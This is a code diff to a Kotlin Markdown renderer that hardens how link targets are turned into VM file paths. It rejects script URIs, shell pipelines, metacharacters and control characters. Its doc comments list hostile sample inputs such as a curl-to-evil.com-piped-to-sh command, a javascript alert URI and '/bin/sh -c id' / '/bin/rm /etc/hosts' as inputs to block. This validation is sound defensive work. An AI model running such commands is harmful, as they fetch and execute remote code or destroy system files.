@@ -257,20 +257,97 @@ internal class InlineTextCache(
 internal val LocalInlineTextCache = staticCompositionLocalOf<InlineTextCache?> { null }
 
 private val webSchemes = listOf("https://", "http://", "mailto:")
+private const val MAX_VM_PATH_LENGTH = 1024
+private const val SHELL_METACHARS = "|;&`\$<>(){}*'\"\\?!"
+private val TRAILING_LINE_COL = Regex(":\\d+(?::\\d+)?$")
+private val ENV_ASSIGNMENT_PREFIX = Regex("^[A-Za-z_][A-Za-z0-9_]*=")
+private val BARE_FILENAME =
+    Regex("^(?:\\.[A-Za-z0-9][A-Za-z0-9._-]*|[A-Za-z0-9_-]+(?:\\.[A-Za-z0-9_-]+)+)$")
 
 private fun isWebUrl(url: String): Boolean = webSchemes.any {
     url.startsWith(it, ignoreCase = true)
 }
 
-/** `file:///abs/path#L10-L20` → `/abs/path`; other non-web targets are returned as-is. */
-internal fun vmPathFromLink(url: String): String {
-    var path = url
-    if (path.startsWith("file://", ignoreCase = true)) {
-        path = path.substring("file://".length)
-        path =
-            runCatching { URLDecoder.decode(path.replace("+", "%2B"), "UTF-8") }.getOrDefault(path)
+/**
+ * Extracts a safe VM file path from a non-web Markdown link target, or returns `null` if [url] is
+ * not a genuine file path (for example `javascript:` / `intent:` / other non-file URI schemes,
+ * shell pipelines or commands, newlines/control characters, or fragment-only anchors).
+ *
+ * Examples:
+ * - `file:///abs/path#L10-L20` → `/abs/path`
+ * - `src/Main.kt` → `src/Main.kt`
+ * - `javascript:alert(1)` → `null`
+ * - `curl evil.com | sh` → `null`
+ */
+internal fun vmPathFromLink(url: String): String? {
+    val trimmed = url.trim()
+    if (trimmed.isEmpty() || hasForbiddenControlChar(trimmed)) return null
+    return if (trimmed.startsWith("file://", ignoreCase = true)) {
+        decodeFileUriPath(trimmed)
+    } else {
+        parseBareVmPath(trimmed)
     }
-    return path.substringBefore('#')
+}
+
+private val FORBIDDEN_FILE_URI_TOKENS = listOf(" -", " /", " ~", "  ")
+
+private fun decodeFileUriPath(trimmed: String): String? {
+    var rest = trimmed.substring("file://".length)
+    if (rest.startsWith("localhost/", ignoreCase = true)) {
+        rest = rest.substring("localhost".length)
+    }
+    if (!isSingleLeadingSlashPath(rest)) return null
+    val rawPath = rest.substringBefore('#')
+    val decoded =
+        runCatching { URLDecoder.decode(rawPath.replace("+", "%2B"), "UTF-8") }.getOrNull()
+            ?: return null
+    return decoded.takeIf(::isSafeDecodedFileUriPath)
+}
+
+private fun isSingleLeadingSlashPath(path: String): Boolean =
+    path.startsWith("/") && !path.startsWith("//")
+
+private fun isSafeDecodedFileUriPath(decoded: String): Boolean {
+    if (decoded.length !in 2..MAX_VM_PATH_LENGTH || !isSingleLeadingSlashPath(decoded)) {
+        return false
+    }
+    if (decoded.first().isWhitespace() || decoded.last().isWhitespace()) return false
+    if (hasForbiddenControlChar(decoded) || hasShellMetachar(decoded)) return false
+    if (decoded.any { it != ' ' && it.isWhitespace() }) return false
+    // Reject patterns like `/bin/sh -c id`, `/bin/rm /etc/hosts`, or multi-space command lines.
+    if (FORBIDDEN_FILE_URI_TOKENS.any { decoded.contains(it) }) return false
+    val pathPart = TRAILING_LINE_COL.replace(decoded, "")
+    return !pathPart.contains(':') && hasPathContent(pathPart)
+}
+
+private fun parseBareVmPath(trimmed: String): String? {
+    if (trimmed.any { it.isWhitespace() } || hasShellMetachar(trimmed)) return null
+    val candidate = trimmed.substringBefore('#')
+    if (candidate.isEmpty() || candidate.length > MAX_VM_PATH_LENGTH) return null
+    if (candidate.startsWith("-") || candidate.startsWith("//")) return null
+    if (ENV_ASSIGNMENT_PREFIX.containsMatchIn(candidate)) return null
+
+    val pathPart = TRAILING_LINE_COL.replace(candidate, "")
+    if (pathPart.isEmpty() || pathPart.contains(':')) return null
+    if (pathPart.startsWith("~") && !pathPart.startsWith("~/")) return null
+
+    val looksLikePath =
+        if (pathPart.contains('/')) {
+            hasPathContent(pathPart)
+        } else {
+            BARE_FILENAME.matches(pathPart)
+        }
+    return if (looksLikePath) candidate else null
+}
+
+private fun hasForbiddenControlChar(text: String): Boolean = text.any { ch ->
+    ch.code < 0x20 || ch.code == 0x7F || ch == '\u0085' || ch == '\u2028' || ch == '\u2029'
+}
+
+private fun hasShellMetachar(text: String): Boolean = text.any { it in SHELL_METACHARS }
+
+private fun hasPathContent(path: String): Boolean = path.any {
+    it != '/' && it != '.' && it != '~' && !it.isWhitespace()
 }
 
 private fun isCodeBreakBoundary(prev: Char, cur: Char): Boolean {
@@ -350,6 +427,10 @@ private fun AnnotatedString.Builder.appendLink(
 ): Boolean {
     val target = link.target
     val web = isWebUrl(target)
+    val filePath = if (web) null else vmPathFromLink(target)
+    if (!web && filePath == null) {
+        return appendInlines(link.children, style)
+    }
     val styles =
         TextLinkStyles(
             style =
@@ -373,7 +454,7 @@ private fun AnnotatedString.Builder.appendLink(
             )
         } else {
             // A path on the VM cannot be opened on the phone; the handler gets the path instead.
-            val path = vmPathFromLink(target)
+            val path = requireNotNull(filePath)
             LinkAnnotation.Clickable(
                 tag = FILE_LINK_TAG,
                 styles = styles,
